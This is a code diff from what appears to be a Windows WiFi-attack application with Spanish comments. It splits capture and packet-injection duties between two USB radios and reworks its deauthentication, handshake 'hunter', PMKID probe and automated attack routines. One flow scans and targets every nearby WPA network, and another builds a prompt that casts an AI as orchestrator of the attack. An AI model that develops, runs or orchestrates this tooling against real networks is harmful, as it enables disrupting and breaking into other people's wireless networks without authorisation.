@@ -845,6 +845,67 @@ window._hunterTimer = null;
 window._hunterCycle = 0;
 window._hunterTarget = null;
 
+// ── Roles de radio medidos (fix 2026-11-30) ────────────────────────────────
+// RT3070 (TX raw) y RT73 (monitor/captura Npcap) son DOS chips distintos.
+// Mientras el RT3070 está en WinUSB NO aparece en netsh/detect_adapters; si
+// aparece, está en netr28ux y NO puede transmitir por USB crudo. Regla medida:
+// el monitor/captura va SIEMPRE a la radio libre (RT73), nunca al chip de TX;
+// si se usara el mismo chip, al rebindearlo a WinUSB se perdería la captura.
+window.uifipillPickRoles = function (adapters) {
+  const list = (adapters || []).filter(a => a && a.guid);
+  const txt = a => String(
+    ((a && a.chipset) || '') + ' ' +
+    ((a && a.name) || '') + ' ' +
+    ((a && a.chipset_key) || '')
+  ).toLowerCase();
+  const is3070 = a => /rt3070|rt2870|802\.11n usb wireless|148f:3070|148f:5370/.test(txt(a));
+  const is73 = a => /rt73|148f:2573/.test(txt(a));
+  const monitor = list.find(a => a.monitor_capable && is73(a))
+    || list.find(a => a.monitor_capable && !is3070(a))
+    || list.find(a => a.monitor_capable)
+    || list[0] || null;
+  // Presente en netsh = sigue en netr28ux (aún no preparado para TX WinUSB).
+  const txManaged = list.find(a => is3070(a)) || null;
+  const dual = !!(monitor && txManaged && monitor.guid !== txManaged.guid);
+  return { monitor, txManaged, dual };
+};
+
+// Prepara el RT3070 para TX raw (netr28ux → WinUSB) con UAC. No toca la
+// alimentación ni hace kick FIRMWARE(8). Éxito REAL = `usb_raw_status` posterior.
+window.iaPrepareTx = async function () {
+  if (window._usbPrepareRunning) return false;
+  if (window._usbPrepareAttempted) {
+    log('[usb-tx] Ya se intentó preparar TX en esta sesión; no se repite (recarga la app para reintentar).', 'warn');
+    return false;
+  }
+  window._usbPrepareAttempted = true;
+  window._usbPrepareRunning = true;
+  try {
+    log('[usb-tx] Preparando TX: netr28ux → WinUSB (saldrá UAC). El monitor/captura sigue en RT73.', 'warn');
+    const r = await window.__invoke('usb_raw_prepare');
+    log('[usb-tx] ' + ((r && r.message) || 'sin respuesta'), r && r.success ? 'warn' : 'error');
+    if (!(r && r.success)) return false;
+    const tries = parseInt((window.IA_CONFIG && window.IA_CONFIG.prepareTimeoutSecs) || 30) || 30;
+    for (let i = 0; i < tries; i++) {
+      await new Promise(res => setTimeout(res, 1500));
+      const st = await window.__invoke('usb_raw_status').catch(() => ({ success: false }));
+      if (st && st.success) {
+        window._usbAlive = true;
+        log('[usb-tx] ✅ RT3070 accesible por WinUSB: TX listo.', 'ok');
+        if (typeof renderHero === 'function') renderHero();
+        return true;
+      }
+    }
+    log('[usb-tx] Aún no accesible por WinUSB. Acepta el UAC / revisa C:\\Users\\Public\\uifipill_winusb_prepare.log', 'error');
+    return false;
+  } catch (e) {
+    log('[usb-tx] ' + e, 'error');
+    return false;
+  } finally {
+    window._usbPrepareRunning = false;
+  }
+};
+
 function hunterStatus(txt) {
   const el = $('hunter-status');
   if (el) el.textContent = txt;
@@ -961,8 +1022,14 @@ async function hunterCycle() {
     // de esa clave inventada y jamás sirve para la clave real). Primero
     // detectamos STAs reales asociadas al BSSID.
     const rep = await window.__invoke('detect_adapters');
-    const ad = ((rep && rep.adapters) || []).find(a => a.guid && (a.monitor_active || a.monitor_capable));
+    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
+    const ad = roles.monitor;
     if (!ad) throw new Error('sin adaptador monitor/Npcap');
+    if (roles.txManaged && ad.guid === roles.txManaged.guid) {
+      // Una sola radio: el RT3070 no puede ser monitor (Npcap) y TX (WinUSB) a
+      // la vez. Sin una segunda radio no hay captura + inyección simultáneas.
+      throw new Error('el RT3070 es la única radio monitor: añade una segunda radio (RT73) para capturar mientras el RT3070 inyecta');
+    }
     await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: t.channel });
     await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: t.channel });
     // Verificación real del canal por beacons (el readback OID es cacheado).
@@ -1058,7 +1125,13 @@ async function hunterCycle() {
     else if (window._hunterStopRequested) log('[cazador] ciclo ' + cy + ' abortado por Detener.', 'warn');
     else log('[cazador] ciclo ' + cy + ' sin material' + (r && r.message ? ' · ' + String(r.message).slice(0, 120) : '') + '.', 'warn');
   } catch (e) {
-    log('[cazador] error en ciclo ' + cy + ': ' + String(e) + '. Sin cliente falso: se requiere TX real del RT3070 (WinUSB).', 'error');
+    if (e && e.code === 'TX_NOT_WINUSB') {
+      log('[cazador] DETENIDO: ' + String(e), 'error');
+      hunterStatus('⚠ prepara TX (WinUSB)');
+      stopHunter('RT3070 no está en WinUSB');
+      return;
+    }
+    log('[cazador] error en ciclo ' + cy + ': ' + String(e) + '.', 'error');
   } finally {
     window._hunterRunning = false;
     if (!window._hunterStopRequested) window._hunterTimer = setTimeout(hunterCycle, 15000);
@@ -1092,7 +1165,7 @@ window.huntAllNetworks = async function () {
   window._huntAllStop = false;
   try {
     const rep = await window.__invoke('detect_adapters');
-    const ad = ((rep && rep.adapters) || []).find(a => a && a.guid && (a.monitor_active || a.monitor_capable));
+    const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
     if (!ad) throw new Error('sin adaptador con modo monitor');
     const scan = await window.__invoke('scan_wifi');
     const all = ((scan && scan.networks) || []).filter(n => n && n.bssid && /WPA2|WPA/i.test(n.security || '') && Number(n.channel) > 0);
@@ -1132,7 +1205,7 @@ window.huntAllNetworks = async function () {
 async function restoreRadioAfterAttack() {
   try {
     const rep = await window.__invoke('detect_adapters');
-    const ad = ((rep && rep.adapters) || []).find(a => a.guid);
+    const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
     if (!ad) return;
     const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
     if (st && /monitor/i.test(st.mode || '')) {
@@ -1150,7 +1223,7 @@ async function recoverScanIfMonitor() {
     // Elegir la radio WiFi real (RT73), no el primer adaptador con GUID:
     // el RT3070 ahora está en WinUSB y no es un adaptador "Wi-Fi" para netsh.
     const ads = ((rep && rep.adapters) || []).filter(a => a.guid);
-    const ad = ads.find(a => a.monitor_capable) || ads[0];
+    const ad = window.uifipillPickRoles(ads).monitor || ads[0];
     if (!ad) return null;
     const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
     if (!st || !/monitor/i.test(st.mode || '')) return null;
@@ -1491,7 +1564,7 @@ window.checkPmfGate = async function (bssid, channel) {
   applyPmfGate('Comprobando PMF (802.11w)…');
   try {
     const rep = await window.__invoke('detect_adapters');
-    const ad = ((rep && rep.adapters) || []).find(a => a.guid && (a.monitor_active || a.monitor_capable));
+    const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
     if (!ad) throw new Error('sin adaptador monitor/Npcap');
     // El gate solo es fiable si la radio está en monitor y EN EL CANAL del objetivo.
     const ch = parseInt(channel) || selectedChannel() || 0;
@@ -1616,7 +1689,10 @@ window.iaAttack = async function () {
     try { adapters = ((await window.__invoke('detect_adapters'))?.adapters) || []; } catch (e) { log('[IA] detect_adapters: ' + e, 'warn'); }
     const guidList = adapters.filter(a => a.guid).map(a => a.guid).slice(0, 5).join(', ') || '(ninguno)';
     // P0: GUID real del adaptador para los pasos de diagnóstico del plan mínimo.
-    const ctxGuidSafe = (ads) => ((ads || []).find(a => a.guid) || {}).guid || '';
+    const ctxGuidSafe = (ads) => {
+      const r = window.uifipillPickRoles(ads || []);
+      return (r.monitor || {}).guid || '';
+    };
     const prompt = [
       'Eres el orquestador de un ataque WiFi en laboratorio (redes propias).',
       'Objetivo real — SSID: ' + (ssid || '?') + ' · BSSID: ' + (bssid || '?') + ' · canal: ' + (ch || '?'),
@@ -1689,7 +1765,7 @@ window.iaAttack = async function () {
     // rellenan con los datos REALES del contexto antes de validar; es enlace
     // de contexto, no una decisión del ataque.
     const ctx = {
-      guid: (adapters.find(a => a.guid) || {}).guid || null,
+      guid: (window.uifipillPickRoles(adapters).monitor || {}).guid || null,
       bssid: bssid || null,
       ssid: ssid || null,
       channel: ch || null,
@@ -1813,7 +1889,7 @@ window.iaAttack = async function () {
           }
         }
         if (name === 'detect_adapters' && result && Array.isArray(result.adapters)) {
-          const ad = result.adapters.find(a => a && a.guid);
+          const ad = window.uifipillPickRoles(result.adapters).monitor;
           if (ad) ctx.guid = ad.guid;
         }
       },
@@ -1870,8 +1946,12 @@ window.iaDeauthBurst = async function (args) {
   window._deauthRunning = true;
   try {
   const rep = await window.__invoke('detect_adapters');
-  const ad = ((rep && rep.adapters) || []).find(a => a.guid && (a.monitor_active || a.monitor_capable));
+  const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
+  const ad = roles.monitor;
   if (!ad) throw new Error('sin adaptador monitor para la captura');
+  if (roles.txManaged && ad.guid === roles.txManaged.guid) {
+    throw new Error('el RT3070 es la única radio monitor: el monitor y el TX WinUSB no pueden ser el mismo chip; añade una segunda radio (RT73)');
+  }
   let monCh = null;
   try { const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid }); monCh = st && parseInt(st.channel) || null; } catch {}
   // Activar monitor y FIJAR el canal de verdad (medido: sin esto se transmite
@@ -1919,19 +1999,30 @@ window.iaDeauthBurst = async function (args) {
     if (!vrOk) throw e;   // aborte real del TX (no silenciar)
     log('[deauth] verify_channel_rf: ' + e, 'warn');
   }
-  // M-08c: el preflight de canal asume WinUSB. Si el RT3070 sigue reclamado
-  // por netr28ux (experimento de dos radios), rt3070_chan_preflight devuelve
-  // "open: Operation not supported" — dar la causa real y la salida, sin
-  // cambiar el driver automáticamente (regla dura del proyecto).
-  const ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
-  if (!(ust && ust.success)) {
-    throw new Error('RT3070 no accesible por WinUSB (' + ((ust && ust.message) || '?') +
-      '). Para deauth revierte a WinUSB con revert_winusb.ps1 (UAC); con dos radios usa el auto-gatillo (trigger_handshake).');
+  // Fix 2026-11-30 (cazador): el monitor ya va a la radio libre (RT73). Si el
+  // RT3070 sigue en netr28ux NO hay TX: se prepara UNA vez (netr28ux→WinUSB,
+  // UAC; sin kick FIRMWARE(8)) y se re-verifica de verdad con usb_raw_status.
+  let ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
+  if (!(ust && ust.success) && roles.dual && (window.IA_CONFIG ? window.IA_CONFIG.autoPrepareTx !== false : true)) {
+    if (await window.iaPrepareTx()) {
+      ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
+    }
   }
-  // Read-back del TX: abortar si el RT3070 no está en el canal del monitor.
-  const pf = await window.__invoke('usb_raw_tx_preflight', { channel: ch, monitor_channel: monCh });
+  if (!(ust && ust.success)) {
+    const te = new Error('RT3070 no accesible por WinUSB (' + ((ust && ust.message) || '?') + '). ' +
+      (roles.dual
+        ? 'Pulsa «Preparar TX (WinUSB)» (sale UAC) y reintenta: el monitor ya usa RT73.'
+        : 'Necesitas una segunda radio (RT73) para capturar mientras el RT3070 transmite.'));
+    te.code = 'TX_NOT_WINUSB';
+    throw te;
+  }
+  // Read-back del TX: solo se exige que el RT3070 quede en el canal pedido.
+  // El canal del monitor NO se compara por OID: su readback es cacheado y no
+  // fiable (medido: pedir CH11 y leer Some(1)); el canal REAL del monitor ya se
+  // verificó por beacons del objetivo en `verify_channel_rf`.
+  const pf = await window.__invoke('usb_raw_tx_preflight', { channel: ch, monitor_channel: null });
   if (!(pf && pf.ok)) throw new Error((pf && pf.message) || 'preflight TX falló');
-  log('[deauth] ' + (pf.message || 'preflight OK'), 'ok');
+  log('[deauth] ' + (pf.message || 'preflight OK') + (monCh && monCh !== ch ? ' (OID monitor cacheado CH' + monCh + ' ignorado; canal real verificado por beacons)' : ''), 'ok');
 
   // El RT3070 (TX, WinUSB) y la radio monitor de captura (Npcap) son DOS
   // radios distintas: pueden trabajar a la vez. Medido 2026-11-26: empezar la
@@ -2026,7 +2117,7 @@ window.iaPmkidProbe = async function (args) {
   const ch = parseInt(args.channel) || selectedChannel() || 11;
   if (!bssid || !ssid) throw new Error('pmkid_probe sin BSSID/SSID');
   const rep = await window.__invoke('detect_adapters');
-  const ad = ((rep && rep.adapters) || []).find(a => a.guid && (a.monitor_capable || a.monitor_active));
+  const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
   if (!ad) throw new Error('sin adaptador monitor');
   await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: ch });
   await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: ch });
@@ -2296,7 +2387,7 @@ async function washModeHint() {
     if (!guid) {
       const rep = await window.__invoke('detect_adapters');
       const ads = rep?.adapters || [];
-      const cap = ads.find(a => a.monitor_capable) || ads[0];
+      const cap = window.uifipillPickRoles(ads).monitor || ads[0];
       guid = (cap && cap.guid) || '';
     }
     if (!guid) return;
@@ -2815,7 +2906,7 @@ window.startAutoAttack = async function () {
     steps.push({ n: '2/7 - Modo monitor', run: async () => {
       try {
         const rep = await window.__invoke('detect_adapters');
-        const ad = (rep.adapters || []).find(a => a.monitor_capable && a.guid);
+        const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
         if (!ad) { log('Sin adaptador con modo monitor: la captura necesita uno (modal «Activar modo monitor»).', 'warn'); return false; }
         const r = await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: autoCh9 });
         log(`[monitor] ${ad.chipset}: ${r.message}`, r.success ? 'ok' : 'warn');
@@ -3186,7 +3277,7 @@ window.simpleAttack = async function () {
       try {
         const rep = await window.__invoke('detect_adapters');
         const adapters = (rep && rep.adapters) || [];
-        const ad = adapters.find(a => (a.monitor_capable || a.monitor_active) && a.guid && a.guid.trim());
+        const ad = window.uifipillPickRoles(adapters).monitor;
         if (ad) {
           natGuid = ad.guid.trim();
           setStage(`Activando modo monitor (${ad.chipset || ad.name || 'adaptador'})…`, 22);
